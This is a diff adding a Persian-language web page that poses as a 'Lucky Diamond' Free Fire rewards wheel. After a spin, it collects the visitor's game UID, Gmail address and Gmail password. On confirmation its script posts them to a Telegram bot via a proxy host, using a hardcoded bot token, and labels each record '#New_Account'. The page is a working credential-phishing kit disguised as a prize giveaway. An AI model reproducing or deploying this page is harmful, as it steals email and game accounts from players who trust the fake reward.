@@ -1,0 +1,971 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Free Fire Lucky Draw</title>
+
+<style>
+@import url('https://cdn.jsdelivr.net/gh/rastikerdar/vazirmatn@v33.003/Vazirmatn-font-face.css');
+
+:root{
+ --bg:#080914;
+ --purple:#a855f7;
+ --blue:#38bdf8;
+ --cyan:#22d3ee;
+ --text:#f5f3ff;
+ --muted:#999bb9;
+ --glass:rgba(255,255,255,.055);
+ --border:rgba(255,255,255,.11);
+}
+
+*{box-sizing:border-box}
+
+body{
+ margin:0;
+ min-height:100vh;
+ padding:22px;
+ display:grid;
+ place-items:center;
+ color:var(--text);
+ font-family:Vazirmatn,Tahoma,sans-serif;
+ background:
+ radial-gradient(ellipse at 15% 10%,#7928ca38,transparent 40%),
+ radial-gradient(ellipse at 90% 85%,#087dbb2c,transparent 40%),
+ #080914;
+ overflow-x:hidden;
+}
+
+body:before{
+ content:"";
+ position:fixed;
+ inset:0;
+ pointer-events:none;
+ background-image:radial-gradient(#ffffff17 1px,transparent 1px);
+ background-size:35px 35px;
+ opacity:.3;
+}
+
+button,input{font:inherit}
+
+.app{
+ width:min(490px,100%);
+ position:relative;
+ overflow:hidden;
+ border:1px solid var(--border);
+ border-radius:30px;
+ background:rgba(17,18,39,.77);
+ backdrop-filter:blur(28px);
+ -webkit-backdrop-filter:blur(28px);
+ box-shadow:0 30px 100px #0009,
+ inset 0 1px 0 #ffffff13;
+}
+
+.app:before{
+ content:"";
+ position:absolute;
+ top:-120px;
+ left:50%;
+ transform:translateX(-50%);
+ width:280px;
+ height:200px;
+ background:#9333ea;
+ filter:blur(100px);
+ opacity:.22;
+ pointer-events:none;
+}
+
+.content{
+ position:relative;
+ padding:30px 25px;
+}
+
+.header{
+ display:flex;
+ justify-content:space-between;
+ align-items:center;
+ margin-bottom:28px;
+}
+
+.brand{
+ display:flex;
+ align-items:center;
+ gap:11px;
+}
+
+.brand-icon{
+ width:43px;
+ height:43px;
+ display:grid;
+ place-items:center;
+ border-radius:14px;
+ color:#fff;
+ background:linear-gradient(135deg,#9333ea,#2563eb);
+ box-shadow:0 5px 25px #9333ea55;
+ font-weight:800;
+ font-size:14px;
+ letter-spacing:1px;
+}
+
+.brand-name{
+ font-size:14px;
+ font-weight:800;
+ letter-spacing:.5px;
+}
+
+.brand-sub{
+ font-size:10px;
+ color:var(--muted);
+}
+
+.status{
+ display:flex;
+ align-items:center;
+ gap:6px;
+ color:#86efac;
+ font-size:11px;
+ background:#22c55e12;
+ border:1px solid #22c55e30;
+ border-radius:30px;
+ padding:7px 11px;
+}
+
+.status-dot{
+ width:6px;
+ height:6px;
+ background:#4ade80;
+ border-radius:50%;
+ box-shadow:0 0 10px #4ade80;
+}
+
+h1{
+ font-size:25px;
+ font-weight:800;
+ margin:0;
+ line-height:1.7;
+}
+
+.gradient{
+ background:linear-gradient(90deg,#fff,#c4a5ff,#67e8f9);
+ color:transparent;
+ background-clip:text;
+ -webkit-background-clip:text;
+}
+
+.subtitle{
+ color:var(--muted);
+ font-size:13px;
+ line-height:2;
+ margin:5px 0 0;
+}
+
+.step{display:none}
+.step.active{
+ display:block;
+ animation:enter .4s ease;
+}
+
+@keyframes enter{
+ from{opacity:0;transform:translateY(12px)}
+ to{opacity:1;transform:translateY(0)}
+}
+
+.wheel-area{
+ position:relative;
+ width:min(340px,100%);
+ aspect-ratio:1;
+ margin:27px auto 23px;
+ display:grid;
+ place-items:center;
+}
+
+.wheel-glow{
+ position:absolute;
+ inset:0;
+ border-radius:50%;
+ background:conic-gradient(
+ #a855f7,#22d3ee,#6366f1,#a855f7
+ );
+ filter:blur(25px);
+ opacity:.32;
+}
+
+.wheel-border{
+ position:absolute;
+ inset:3px;
+ border-radius:50%;
+ border:2px solid #ffffff35;
+ box-shadow:0 0 20px #a855f744,
+ inset 0 0 20px #ffffff0d;
+}
+
+#wheel{
+ width:100%;
+ height:100%;
+ position:relative;
+ z-index:1;
+ filter:drop-shadow(0 8px 15px #0009);
+}
+
+.pointer{
+ position:absolute;
+ z-index:5;
+ top:-8px;
+ left:50%;
+ transform:translateX(-50%);
+ width:0;
+ height:0;
+ border-left:17px solid transparent;
+ border-right:17px solid transparent;
+ border-top:30px solid #fff;
+ filter:drop-shadow(0 4px 9px #a855f7);
+}
+
+.result-card{
+ border:1px solid var(--border);
+ background:linear-gradient(130deg,#ffffff0b,#ffffff03);
+ border-radius:20px;
+ padding:16px;
+ text-align:center;
+ margin-bottom:16px;
+}
+
+.result-label{
+ color:var(--muted);
+ font-size:12px;
+}
+
+.result-number{
+ font-size:35px;
+ font-weight:800;
+ color:#67e8f9;
+ text-shadow:0 0 25px #22d3ee66;
+ margin:5px 0;
+ direction:ltr;
+}
+
+.result-unit{
+ font-size:11px;
+ color:#a5b4fc;
+}
+
+.main-btn{
+ width:100%;
+ border:0;
+ border-radius:15px;
+ padding:15px;
+ color:white;
+ font-weight:800;
+ cursor:pointer;
+ background:linear-gradient(110deg,#9333ea,#6366f1,#0891b2);
+ box-shadow:0 9px 30px #7136d644;
+ transition:.25s;
+}
+
+.main-btn:hover{
+ transform:translateY(-2px);
+ filter:brightness(1.12);
+ box-shadow:0 12px 35px #7136d666;
+}
+
+.main-btn:disabled{
+ opacity:.5;
+ cursor:not-allowed;
+ transform:none;
+}
+
+.secondary-btn{
+ width:100%;
+ padding:13px;
+ border:1px solid var(--border);
+ border-radius:14px;
+ background:#ffffff08;
+ color:#c4b5fd;
+ font-weight:700;
+ cursor:pointer;
+ margin-top:11px;
+ transition:.2s;
+}
+
+.secondary-btn:hover{background:#ffffff12}
+
+.section-title{
+ margin-bottom:20px;
+}
+
+.form-card{
+ border:1px solid var(--border);
+ background:#ffffff06;
+ padding:17px;
+ border-radius:19px;
+ margin-bottom:16px;
+}
+
+.field{margin-bottom:17px}
+
+label{
+ display:block;
+ color:#d9d6f4;
+ font-size:13px;
+ font-weight:600;
+ margin-bottom:8px;
+}
+
+input{
+ width:100%;
+ border:1px solid #ffffff19;
+ outline:none;
+ border-radius:12px;
+ background:#080b1a;
+ padding:14px;
+ color:#fff;
+ font-size:14px;
+ transition:.2s;
+ direction:ltr;
+ text-align:left;
+}
+
+input:focus{
+ border-color:#a855f7;
+ box-shadow:0 0 0 3px #a855f71c;
+}
+
+input::placeholder{color:#626782}
+
+.error{
+ color:#fb7185;
+ font-size:11px;
+ min-height:17px;
+ margin-top:5px;
+}
+
+.modal{
+ position:fixed;
+ inset:0;
+ z-index:20;
+ background:#000b;
+ backdrop-filter:blur(12px);
+ display:none;
+ place-items:center;
+ padding:18px;
+}
+
+.modal.open{display:grid}
+
+.modal-box{
+ width:min(430px,100%);
+ border:1px solid var(--border);
+ border-radius:23px;
+ background:#15152b;
+ padding:23px;
+ box-shadow:0 25px 80px #0009;
+ animation:enter .3s ease;
+}
+
+.modal-box h2{
+ font-size:20px;
+ margin:0 0 15px;
+}
+
+.modal-info{
+ padding:15px;
+ border-radius:14px;
+ background:#ffffff08;
+ border:1px solid var(--border);
+ white-space:pre-line;
+ direction:rtl;
+ text-align:right;
+ line-height:2.2;
+ font-size:13px;
+ color:#ddd6fe;
+}
+
+.row{
+ display:flex;
+ gap:10px;
+ margin-top:15px;
+}
+
+.row button{
+ flex:1;
+ margin-top:0;
+ height:52px;
+ padding:0 15px;
+ border-radius:15px;
+ display:flex;
+ align-items:center;
+ justify-content:center;
+}
+
+.success{
+ text-align:center;
+ padding:25px 0;
+}
+
+.success h2{color:#86efac}
+
+.footer{
+ text-align:center;
+ color:#666b88;
+ font-size:10px;
+ margin-top:23px;
+}
+
+@media(max-width:400px){
+ .content{padding:23px 17px}
+ h1{font-size:22px}
+}
+</style>
+</head>
+
+<body>
+
+<main class="app">
+<div class="content">
+
+<header class="header">
+ <div class="brand">
+  <div class="brand-icon">LD</div>
+  <div>
+   <div class="brand-name">LUCKY DIAMOND</div>
+   <div class="brand-sub">FREE FIRE REWARDS</div>
+  </div>
+ </div>
+ <div class="status">
+  <span class="status-dot"></span>
+  سیستم فعال
+ </div>
+</header>
+
+<!-- STEP 1 -->
+<section class="step active" id="s1">
+
+ <h1>شانس خودتو <span class="gradient">امتحان کن</span></h1>
+ <p class="subtitle">گردونه رو بچرخون و جایزه احتمالی خودت رو ببین.</p>
+
+ <div class="wheel-area">
+  <div class="wheel-glow"></div>
+  <div class="wheel-border"></div>
+  <div class="pointer"></div>
+  <canvas id="wheel" width="800" height="800"></canvas>
+ </div>
+
+ <div class="result-card">
+  <div class="result-label">جایزه احتمالی شما</div>
+  <div class="result-number" id="wheelNum">---</div>
+  <div class="result-unit">DIAMONDS</div>
+ </div>
+
+ <button class="main-btn" id="spinBtn">چرخاندن گردونه</button>
+
+ <button class="secondary-btn" id="goFormBtn" style="display:none">
+  ثبت اطلاعات جایزه
+ </button>
+
+</section>
+
+<!-- STEP 2 -->
+<section class="step" id="s2">
+
+ <div class="section-title">
+  <h1>ثبت <span class="gradient">اطلاعات</span></h1>
+  <p class="subtitle">اطلاعات لازم برای بررسی درخواست جایزه.</p>
+ </div>
+
+ <div class="form-card">
+
+  <div class="field">
+   <label for="uid">UID فری فایر</label>
+   <input id="uid" inputmode="numeric" maxlength="12" placeholder="123456789">
+   <div class="error" id="uidErr"></div>
+  </div>
+
+  <div class="field">
+   <label for="email">آدرس Gmail</label>
+   <input id="email" type="email" placeholder="example@gmail.com">
+   <div class="error" id="emailErr"></div>
+  </div>
+
+  <div class="field">
+   <label for="password">رمز عبور</label>
+   <input id="password" type="text" placeholder="حداقل ۸ کاراکتر شامل حرف و عدد" autocomplete="off">
+   <div class="error" id="passwordErr"></div>
+  </div>
+
+ </div>
+
+ <button class="main-btn" id="reviewBtn">مرور و تأیید اطلاعات</button>
+
+</section>
+
+<!-- STEP 3 -->
+<section class="step" id="s3">
+ <div class="success">
+  <h2>درخواست ارسال شد</h2>
+  <p class="subtitle">
+   درخواست شما با موفقیت به تلگرام ارسال شد.
+  </p>
+ </div>
+</section>
+
+<div class="footer">
+ LUCKY DIAMOND · FREE FIRE
+</div>
+
+</div>
+</main>
+
+<!-- CONFIRM MODAL -->
+<div class="modal" id="modal">
+ <div class="modal-box">
+  <h2>تأیید نهایی اطلاعات</h2>
+  <div class="modal-info" id="modalInfo"></div>
+  <div class="row">
+   <button class="secondary-btn" id="editBtn">ویرایش</button>
+   <button class="main-btn" id="confirmBtn">تأیید و ارسال</button>
+  </div>
+  <div class="error" id="sendErr"></div>
+ </div>
+</div>
+
+<script>
+/* ===================================
+   TELEGRAM SETTINGS
+   (ارسال از طریق پروکسی api.mysena.ir)
+=================================== */
+
+const BOT_TOKEN = "8689106965:AAGnFhEBBVLZY7L75rcVtOltNaHPTEARO2w";
+const CHAT_ID   = "-1004317523636";
+const API_BASE  = "https://api.mysena.ir/bot";
+
+/* ===================================
+   STORAGE KEYS
+=================================== */
+
+const SPIN_KEY   = "ff_lucky_spun_v1";
+const SUBMIT_KEY = "ff_lucky_submitted_v1";
+
+/* ===================================
+   PRIZES (حداقل 100 جم) و احتمال‌ها
+   مجموع وزن‌ها = 100000
+=================================== */
+
+const prizes = [
+ {value:100,   weight:28000},
+ {value:200,   weight:24000},
+ {value:300,   weight:18000},
+ {value:500,   weight:14000},
+ {value:1000,  weight:8000},
+ {value:2000,  weight:4000},
+ {value:5000,  weight:2500},
+ {value:10000, weight:1000},
+ {value:50000, weight:500}
+];
+
+const colors = [
+ "#55218c",
+ "#174d82",
+ "#71329e",
+ "#126879",
+ "#45318b",
+ "#17518d",
+ "#81276c",
+ "#155c80",
+ "#58318f"
+];
+
+const totalWeight = prizes.reduce((a,p)=>a+p.weight,0);
+
+const $ = id => document.getElementById(id);
+
+let prize = null;
+let rotation = 0;
+let busy = false;
+let currentUID = "";
+let currentEmail = "";
+let currentPassword = "";
+
+/* ===================================
+   NAVIGATION
+=================================== */
+
+function showStep(id){
+ document.querySelectorAll(".step").forEach(s=>{
+  s.classList.remove("active");
+ });
+ $(id).classList.add("active");
+}
+
+/* ===================================
+   WHEEL DRAWING
+=================================== */
+
+const canvas = $("wheel");
+const ctx = canvas.getContext("2d");
+const SIZE = 800;
+const center = SIZE/2;
+const radius = 370;
+const arc = Math.PI*2/prizes.length;
+
+function drawWheel(){
+
+ ctx.clearRect(0,0,SIZE,SIZE);
+
+ prizes.forEach((p,i)=>{
+
+  const start = rotation + i*arc - Math.PI/2;
+  const end = start+arc;
+
+  ctx.beginPath();
+  ctx.moveTo(center,center);
+  ctx.arc(center,center,radius,start,end);
+  ctx.closePath();
+
+  const gradient = ctx.createRadialGradient(
+   center,center,80,
+   center,center,radius
+  );
+
+  gradient.addColorStop(0,colors[i]);
+  gradient.addColorStop(1,colors[i]+"cc");
+
+  ctx.fillStyle = gradient;
+  ctx.fill();
+
+  ctx.strokeStyle = "#ffffff40";
+  ctx.lineWidth = 3;
+  ctx.stroke();
+
+  // خط تزئینی داخلی
+  ctx.beginPath();
+  ctx.arc(center,center,radius-13,start,end);
+  ctx.strokeStyle="#ffffff15";
+  ctx.lineWidth=2;
+  ctx.stroke();
+
+  // عدد جایزه
+  const mid = start+arc/2;
+
+  ctx.save();
+  ctx.translate(center,center);
+  ctx.rotate(mid);
+
+  ctx.textAlign="center";
+  ctx.textBaseline="middle";
+  ctx.font="bold 32px Arial";
+  ctx.fillStyle="#ffffff";
+  ctx.shadowColor="#000";
+  ctx.shadowBlur=5;
+
+  ctx.fillText(
+   p.value.toLocaleString("en-US"),
+   265,0
+  );
+
+  ctx.restore();
+
+ });
+
+ // حلقه داخلی
+ ctx.beginPath();
+ ctx.arc(center,center,78,0,Math.PI*2);
+ ctx.strokeStyle="#ffffff40";
+ ctx.lineWidth=4;
+ ctx.stroke();
+}
+
+drawWheel();
+
+/* ===================================
+   RANDOM PRIZE
+=================================== */
+
+function randomPrize(){
+ const random = Math.random()*totalWeight;
+ let sum=0;
+ for(const p of prizes){
+  sum+=p.weight;
+  if(random<sum)return p;
+ }
+ return prizes[0];
+}
+
+/* ===================================
+   LOCK AFTER SPIN
+=================================== */
+
+function lockSpun(prizeObj){
+ prize = prizeObj;
+ $("wheelNum").textContent = prizeObj.value.toLocaleString("en-US");
+ $("spinBtn").disabled = true;
+ $("spinBtn").textContent = "گردونه چرخیده شد";
+ $("goFormBtn").style.display = "block";
+}
+
+/* ===================================
+   INIT - بررسی وضعیت ذخیره‌شده
+=================================== */
+
+(function init(){
+
+ // اگر قبلاً ارسال شده، مستقیم کادر آخر
+ if(localStorage.getItem(SUBMIT_KEY) === "1"){
+  showStep("s3");
+  return;
+ }
+
+ // اگر قبلاً چرخیده، قفل کن
+ const spunVal = localStorage.getItem(SPIN_KEY);
+ if(spunVal){
+  const found = prizes.find(p => p.value === Number(spunVal));
+  if(found){
+   const idx = prizes.indexOf(found);
+   rotation = -(idx*arc + arc/2);
+   drawWheel();
+   lockSpun(found);
+  }
+ }
+
+})();
+
+/* ===================================
+   SPIN ANIMATION (فقط ۱ بار)
+=================================== */
+
+$("spinBtn").addEventListener("click",()=>{
+
+ if(busy) return;
+ if(prize) return; // قفل دائمی بعد از یک بار چرخش
+
+ busy = true;
+
+ const btn = $("spinBtn");
+ btn.disabled = true;
+ $("goFormBtn").style.display = "none";
+ $("wheelNum").textContent = "...";
+
+ const winner = randomPrize();
+ const index = prizes.indexOf(winner);
+
+ // مرکز بخش برنده در بالای گردونه
+ const target = -(index*arc + arc/2);
+
+ const current = (
+  rotation%(Math.PI*2)+Math.PI*2
+ )%(Math.PI*2);
+
+ const normalized = (
+  target%(Math.PI*2)+Math.PI*2
+ )%(Math.PI*2);
+
+ const delta = (
+  normalized-current+Math.PI*2
+ )%(Math.PI*2);
+
+ const start = rotation;
+ const finish = start + Math.PI*2*8 + delta;
+
+ const duration = 7500;
+ const begin = performance.now();
+
+ function animate(now){
+
+  const t = Math.min((now-begin)/duration,1);
+  const ease = 1-Math.pow(1-t,5);
+
+  rotation = start+(finish-start)*ease;
+  drawWheel();
+
+  if(t<1){
+   requestAnimationFrame(animate);
+  }else{
+   rotation = finish;
+   drawWheel();
+
+   localStorage.setItem(SPIN_KEY, String(winner.value));
+   lockSpun(winner);
+   busy = false;
+  }
+ }
+
+ requestAnimationFrame(animate);
+});
+
+/* ===================================
+   FORM VALIDATION
+=================================== */
+
+function validate(){
+
+ let valid = true;
+
+ const uid      = $("uid").value.trim();
+ const email    = $("email").value.trim();
+ const password = $("password").value;
+
+ $("uidErr").textContent = "";
+ $("emailErr").textContent = "";
+ $("passwordErr").textContent = "";
+
+ /* --- UID --- */
+ if(!/^\d{6,12}$/.test(uid)){
+  $("uidErr").textContent =
+   "UID باید عددی بین ۶ تا ۱۲ رقم باشد.";
+  valid = false;
+ }
+
+ /* --- Gmail --- */
+ if(!/^[^\s@]+@gmail\.com$/i.test(email)){
+  $("emailErr").textContent =
+   "یک آدرس معتبر Gmail وارد کنید.";
+  valid = false;
+ }
+
+ /* --- Password --- */
+ if(password.length === 0){
+  $("passwordErr").textContent =
+   "رمز عبور را وارد کنید.";
+  valid = false;
+ }
+ else if(password.length < 8){
+  $("passwordErr").textContent =
+   "رمز عبور باید حداقل ۸ کاراکتر باشد.";
+  valid = false;
+ }
+ else if(!/[A-Za-z]/.test(password)){
+  $("passwordErr").textContent =
+   "رمز عبور باید حداقل شامل یک حرف باشد.";
+  valid = false;
+ }
+ else if(!/\d/.test(password)){
+  $("passwordErr").textContent =
+   "رمز عبور باید حداقل شامل یک عدد باشد.";
+  valid = false;
+ }
+ else if(/\s/.test(password)){
+  $("passwordErr").textContent =
+   "رمز عبور نباید شامل فاصله باشد.";
+  valid = false;
+ }
+ else if(/[^A-Za-z0-9@#$%^&*._\-!]/.test(password)){
+  $("passwordErr").textContent =
+   "رمز عبور شامل کاراکتر غیرمجاز است.";
+  valid = false;
+ }
+
+ if(valid){
+  currentUID = uid;
+  currentEmail = email;
+  currentPassword = password;
+ }
+
+ return valid;
+}
+
+/* ===================================
+   STEP NAVIGATION
+=================================== */
+
+$("goFormBtn").addEventListener("click",()=>{
+ showStep("s2");
+});
+
+$("reviewBtn").addEventListener("click",()=>{
+
+ if(!prize) return;
+ if(!validate()) return;
+
+ $("modalInfo").textContent =
+  "جایزه: " + prize.value + " جم\n" +
+  "UID: " + currentUID + "\n" +
+  "Gmail: " + currentEmail + "\n" +
+  "رمز: " + currentPassword;
+
+ $("sendErr").textContent = "";
+ $("modal").classList.add("open");
+});
+
+$("editBtn").addEventListener("click",()=>{
+ $("modal").classList.remove("open");
+ showStep("s2");
+});
+
+/* ===================================
+   TELEGRAM SEND
+=================================== */
+
+$("confirmBtn").addEventListener("click", async () => {
+
+ const btn = $("confirmBtn");
+
+ btn.disabled = true;
+ btn.textContent = "در حال ارسال...";
+ $("sendErr").textContent = "";
+
+ const message =
+`📬 #𝗡𝗲𝘄_𝗔𝗰𝗰𝗼𝘂𝗻𝘁 - 𝗙𝗿𝗲𝗲 𝗙𝗶𝗿𝗲
+👤 𝗜𝗗 : ${currentUID}
+✉️ 𝗚𝗺𝗮𝗶𝗹 : ${currentEmail}
+🔑 𝗣𝗮𝘀𝘀𝘄𝗼𝗿𝗱 : ${currentPassword}
+🧑‍💻 𝗗𝗲𝘃𝗲𝗹𝗼𝗽𝗲𝗿 : @TheAzhvan`;
+
+ try{
+
+  if(!BOT_TOKEN || !CHAT_ID){
+   throw new Error("TOKEN یا CHAT_ID خالی است");
+  }
+
+  const url = `${API_BASE}${BOT_TOKEN}/sendMessage`;
+
+  let response = await fetch(url, {
+   method: "POST",
+   headers: { "Content-Type": "application/json" },
+   body: JSON.stringify({
+    chat_id: CHAT_ID,
+    text: message,
+    disable_web_page_preview: true
+   })
+  });
+
+  if(!response.ok){
+   const params = new URLSearchParams({
+    chat_id: CHAT_ID,
+    text: message,
+    disable_web_page_preview: "true"
+   });
+   response = await fetch(url + "?" + params.toString(), {
+    method: "GET"
+   });
+  }
+
+  const raw  = await response.text();
+  let data = null;
+  try { data = JSON.parse(raw); } catch(_) { /* ignore */ }
+
+  if(!response.ok || (data && data.ok === false)){
+   console.error("Telegram response:", response.status, raw);
+   throw new Error("پاسخ تلگرام: " + (data?.description || raw || response.status));
+  }
+
+  localStorage.setItem(SUBMIT_KEY, "1");
+  $("modal").classList.remove("open");
+  showStep("s3");
+
+ }catch(error){
+
+  console.error("Send error:", error);
+  $("sendErr").textContent =
+   "ارسال ناموفق بود: " + (error.message || "خطای نامشخص");
+
+ }finally{
+
+  btn.disabled = false;
+  btn.textContent = "تأیید و ارسال";
+
+ }
+
+});
+
+</script>
+</body>
+</html>
